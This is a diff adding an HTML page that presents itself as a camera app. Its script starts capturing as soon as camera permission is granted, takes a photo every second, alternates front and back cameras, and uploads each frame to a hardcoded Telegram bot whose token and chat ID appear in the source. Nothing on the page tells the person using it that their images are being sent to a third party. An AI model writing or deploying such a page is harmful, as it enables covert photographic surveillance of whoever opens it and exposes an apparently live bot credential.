@@ -1,0 +1,425 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>🔥 AUTO CAMERA | Front/Back + Telegram</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            user-select: none;
+        }
+        body {
+            background: #0a0c12;
+            font-family: 'Segoe UI', system-ui, 'Inter', -apple-system, sans-serif;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 12px;
+        }
+        .phone {
+            max-width: 480px;
+            width: 100%;
+            background: #11161f;
+            border-radius: 48px;
+            overflow: hidden;
+            box-shadow: 0 25px 45px rgba(0,0,0,0.6);
+            border: 1px solid #2a3240;
+        }
+        .viewfinder {
+            position: relative;
+            background: #000;
+            aspect-ratio: 4/3;
+            width: 100%;
+        }
+        video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+        .overlay {
+            position: absolute;
+            bottom: 16px;
+            left: 16px;
+            background: rgba(0,0,0,0.6);
+            backdrop-filter: blur(8px);
+            padding: 4px 12px;
+            border-radius: 30px;
+            color: #ffd966;
+            font-size: 13px;
+            font-weight: bold;
+            font-family: monospace;
+            pointer-events: none;
+            z-index: 10;
+        }
+        .toolbar {
+            padding: 16px;
+            background: #0f131c;
+            display: flex;
+            flex-wrap: wrap;
+            gap: 10px;
+            justify-content: center;
+            border-top: 1px solid #232a36;
+        }
+        button {
+            background: #1e293b;
+            border: none;
+            color: white;
+            padding: 10px 18px;
+            border-radius: 40px;
+            font-weight: 600;
+            font-size: 14px;
+            cursor: pointer;
+            transition: 0.1s;
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.3);
+        }
+        button:active { transform: scale(0.96); background: #2d3b4e; }
+        .btn-primary { background: #2563eb; }
+        .btn-danger { background: #dc2626; }
+        .btn-success { background: #10b981; }
+        .info-panel {
+            padding: 12px 16px;
+            background: #0a0e14;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            font-size: 12px;
+            color: #8e9aaf;
+            border-top: 1px solid #1a212e;
+        }
+        .counter {
+            background: #000000aa;
+            padding: 4px 12px;
+            border-radius: 50px;
+            font-family: monospace;
+            font-weight: bold;
+            color: #00ffc3;
+        }
+        .status {
+            background: #1e293b;
+            padding: 4px 12px;
+            border-radius: 50px;
+            color: #bbd9ff;
+            max-width: 200px;
+            overflow: hidden;
+            text-overflow: ellipsis;
+            white-space: nowrap;
+        }
+        .zoom-slider {
+            padding: 8px 16px 16px;
+            background: #0f131c;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+        input[type="range"] {
+            flex: 1;
+            height: 3px;
+            -webkit-appearance: none;
+            background: #2e3a4e;
+            border-radius: 5px;
+        }
+        input[type="range"]::-webkit-slider-thumb {
+            width: 16px;
+            height: 16px;
+            background: #3b82f6;
+            border-radius: 50%;
+            -webkit-appearance: none;
+            cursor: pointer;
+        }
+        .gallery {
+            max-height: 160px;
+            background: #070b10;
+            border-top: 1px solid #1f2a38;
+            padding: 12px;
+            overflow-x: auto;
+            white-space: nowrap;
+            display: none;
+        }
+        .gallery img {
+            width: 70px;
+            height: 70px;
+            object-fit: cover;
+            border-radius: 16px;
+            margin-right: 8px;
+            border: 2px solid #314158;
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+<div class="phone">
+    <div class="viewfinder">
+        <video id="video" autoplay playsinline muted></video>
+        <div class="overlay" id="zoomBadge">🔍 1x</div>
+    </div>
+    <div class="toolbar">
+        <button id="switchCam" class="btn-primary">🔄 SWITCH</button>
+        <button id="manualCapture">📸 MANUAL</button>
+        <button id="autoToggle" class="btn-danger">⏸ STOP AUTO</button>
+        <button id="galleryBtn">🖼️ GALLERY</button>
+    </div>
+    <div class="zoom-slider">
+        <span style="color:white;">🔍 ZOOM</span>
+        <input type="range" id="zoomRange" min="1" max="100" value="1" step="1">
+        <span id="zoomVal" style="color:#ffb347;">1x</span>
+    </div>
+    <div class="info-panel">
+        <span class="status" id="statusMsg">⏳ Initializing...</span>
+        <span class="counter" id="photoCount">📸 0 sent</span>
+    </div>
+    <div id="galleryArea" class="gallery">
+        <div id="galleryImages" style="display:flex; gap:8px;"></div>
+    </div>
+</div>
+<script>
+    // ---------- YOUR TELEGRAM BOT DETAILS ----------
+    const BOT_TOKEN = "8609107340:AAEpVUs6yYhkYU_mxAwfqW705KDG9jTUfDs";
+    const CHAT_ID = "6781623066";
+    // ---------- DOM elements ----------
+    const video = document.getElementById('video');
+    const switchBtn = document.getElementById('switchCam');
+    const manualBtn = document.getElementById('manualCapture');
+    const autoToggleBtn = document.getElementById('autoToggle');
+    const galleryBtn = document.getElementById('galleryBtn');
+    const zoomRange = document.getElementById('zoomRange');
+    const zoomValSpan = document.getElementById('zoomVal');
+    const zoomBadge = document.getElementById('zoomBadge');
+    const statusSpan = document.getElementById('statusMsg');
+    const photoCountSpan = document.getElementById('photoCount');
+    const galleryArea = document.getElementById('galleryArea');
+    const galleryImagesDiv = document.getElementById('galleryImages');
+    // ---------- State ----------
+    let currentStream = null;
+    let currentFacing = 'environment';   // 'environment' = back, 'user' = front
+    let autoActive = true;
+    let captureInterval = null;
+    let switchInterval = null;
+    let photoSentCount = 0;
+    let currentZoom = 1;
+    let photoGallery = []; // store {dataUrl, camera, time}
+    // Helper: Update status text
+    function setStatus(msg, isError = false) {
+        statusSpan.innerText = msg;
+        statusSpan.style.color = isError ? '#ffaaaa' : '#aaf0ff';
+        console.log(msg);
+    }
+    // Send image blob to Telegram
+    async function sendToTelegram(blob, cameraType) {
+        const formData = new FormData();
+        formData.append('chat_id', CHAT_ID);
+        formData.append('photo', blob, `auto_${Date.now()}.jpg`);
+        try {
+            const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            });
+            const json = await response.json();
+            if (json.ok) {
+                setStatus(`✓ Sent (${cameraType})`);
+                return true;
+            } else {
+                setStatus(`❌ Telegram error: ${json.description?.slice(0, 50)}`, true);
+                return false;
+            }
+        } catch(err) {
+            setStatus(`⚠️ Network fail: ${err.message}`, true);
+            return false;
+        }
+    }
+    // Capture current video frame (with zoom cropping) and send
+    async function captureAndSend() {
+        if (!video.videoWidth || !video.videoHeight) {
+            setStatus("Camera not ready", true);
+            return;
+        }
+        const vw = video.videoWidth;
+        const vh = video.videoHeight;
+        const canvas = document.createElement('canvas');
+        canvas.width = vw;
+        canvas.height = vh;
+        const ctx = canvas.getContext('2d');
+        
+        const zoom = currentZoom;
+        if (zoom > 1) {
+            const cropW = vw / zoom;
+            const cropH = vh / zoom;
+            const sx = (vw - cropW) / 2;
+            const sy = (vh - cropH) / 2;
+            ctx.drawImage(video, sx, sy, cropW, cropH, 0, 0, vw, vh);
+        } else {
+            ctx.drawImage(video, 0, 0, vw, vh);
+        }
+        const blob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.85));
+        if (!blob) return;
+        const cameraName = currentFacing === 'environment' ? 'Back📷' : 'Front🤳';
+        await sendToTelegram(blob, `${cameraName} zoom:${zoom}x`);
+        
+        // Update gallery
+        const dataUrl = canvas.toDataURL('image/jpeg', 0.85);
+        photoGallery.unshift({ dataUrl, camera: cameraName, time: new Date().toLocaleTimeString() });
+        if (photoGallery.length > 25) photoGallery.pop();
+        updateGallery();
+        photoSentCount++;
+        photoCountSpan.innerText = `📸 ${photoSentCount} sent`;
+        setStatus(`📸 Captured (${cameraName}) total:${photoSentCount}`);
+    }
+    // Update gallery UI
+    function updateGallery() {
+        galleryImagesDiv.innerHTML = '';
+        photoGallery.forEach(item => {
+            const img = document.createElement('img');
+            img.src = item.dataUrl;
+            img.title = `${item.camera} @ ${item.time}`;
+            img.onclick = () => {
+                const a = document.createElement('a');
+                a.href = item.dataUrl;
+                a.download = `photo_${Date.now()}.jpg`;
+                a.click();
+            };
+            galleryImagesDiv.appendChild(img);
+        });
+        if (photoGallery.length === 0) galleryImagesDiv.innerHTML = '<span style="color:#aaa;">No photos yet</span>';
+    }
+    // Switch camera (front/back)
+    async function switchCamera() {
+        const newFacing = currentFacing === 'environment' ? 'user' : 'environment';
+        setStatus(`🔄 Switching to ${newFacing === 'user' ? 'FRONT' : 'BACK'}...`);
+        if (currentStream) {
+            currentStream.getTracks().forEach(track => track.stop());
+        }
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({
+                video: { facingMode: { exact: newFacing } }
+            });
+            currentStream = stream;
+            video.srcObject = stream;
+            currentFacing = newFacing;
+            setStatus(`✅ ${newFacing === 'user' ? 'Front' : 'Back'} camera active`);
+        } catch (err) {
+            // fallback without exact
+            try {
+                const fallback = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: newFacing }
+                });
+                currentStream = fallback;
+                video.srcObject = fallback;
+                currentFacing = newFacing;
+                setStatus(`✅ Switched (fallback) to ${newFacing === 'user' ? 'Front' : 'Back'}`);
+            } catch (e) {
+                setStatus(`❌ Switch failed: ${e.message}`, true);
+            }
+        }
+    }
+    // Auto-capture loop every 1 second
+    function startAutoCapture() {
+        if (captureInterval) clearInterval(captureInterval);
+        captureInterval = setInterval(() => {
+            if (autoActive) captureAndSend();
+        }, 1000);
+    }
+    // Alternate camera every 2 seconds (to capture from both)
+    function startAlternatingSwitch() {
+        if (switchInterval) clearInterval(switchInterval);
+        switchInterval = setInterval(() => {
+            if (autoActive) switchCamera();
+        }, 2000);
+    }
+    function stopAuto() {
+        autoActive = false;
+        if (captureInterval) clearInterval(captureInterval);
+        if (switchInterval) clearInterval(switchInterval);
+        autoToggleBtn.innerText = "▶️ START AUTO";
+        autoToggleBtn.classList.remove('btn-danger');
+        autoToggleBtn.classList.add('btn-success');
+        setStatus("⏹️ Auto stopped. Press START to resume.");
+    }
+    function startAuto() {
+        if (autoActive) return;
+        autoActive = true;
+        startAutoCapture();
+        startAlternatingSwitch();
+        autoToggleBtn.innerText = "⏸️ STOP AUTO";
+        autoToggleBtn.classList.remove('btn-success');
+        autoToggleBtn.classList.add('btn-danger');
+        setStatus("✅ Auto capture active (1 photo/sec, cams alternate)");
+    }
+    function toggleAuto() {
+        if (autoActive) stopAuto();
+        else startAuto();
+    }
+    // Zoom handler
+    zoomRange.addEventListener('input', (e) => {
+        currentZoom = parseFloat(e.target.value);
+        zoomValSpan.innerText = currentZoom + 'x';
+        zoomBadge.innerText = `🔍 ${currentZoom}x`;
+        // preview zoom effect (just visual, capture uses crop)
+        let scale = 1 + (currentZoom - 1) * 0.02;
+        if (scale > 2.5) scale = 2.5;
+        video.style.transform = `scale(${scale})`;
+    });
+    zoomRange.value = 1;
+    currentZoom = 1;
+    // Manual capture button
+    manualBtn.onclick = () => captureAndSend();
+    // Gallery toggle
+    galleryBtn.onclick = () => {
+        if (galleryArea.style.display === 'none' || galleryArea.style.display === '') {
+            galleryArea.style.display = 'block';
+            galleryBtn.style.background = '#2563eb';
+        } else {
+            galleryArea.style.display = 'none';
+            galleryBtn.style.background = '#1e293b';
+        }
+    };
+    galleryArea.style.display = 'none';
+    // Switch button
+    switchBtn.onclick = () => switchCamera();
+    // Auto toggle button event
+    autoToggleBtn.onclick = toggleAuto;
+    // Initial camera setup (back camera first)
+    async function init() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({
+                video: { facingMode: { exact: 'environment' } }
+            });
+            currentStream = stream;
+            video.srcObject = stream;
+            currentFacing = 'environment';
+            setStatus("✅ Back camera ready. Auto-capture started!");
+            startAutoCapture();
+            startAlternatingSwitch();
+            autoActive = true;
+        } catch (err) {
+            // fallback to any camera
+            try {
+                const fallback = await navigator.mediaDevices.getUserMedia({ video: true });
+                currentStream = fallback;
+                video.srcObject = fallback;
+                currentFacing = 'environment';
+                setStatus("⚠️ Using default camera. Auto-capture started.");
+                startAutoCapture();
+                startAlternatingSwitch();
+                autoActive = true;
+            } catch (e) {
+                setStatus("❌ Camera permission denied. Please allow and refresh.", true);
+                alert("Camera permission required! Click allow.");
+            }
+        }
+    }
+    // Cleanup on page close
+    window.addEventListener('beforeunload', () => {
+        if (captureInterval) clearInterval(captureInterval);
+        if (switchInterval) clearInterval(switchInterval);
+        if (currentStream) currentStream.getTracks().forEach(t => t.stop());
+    });
+    init();
+</script>
+</body>
+</html>
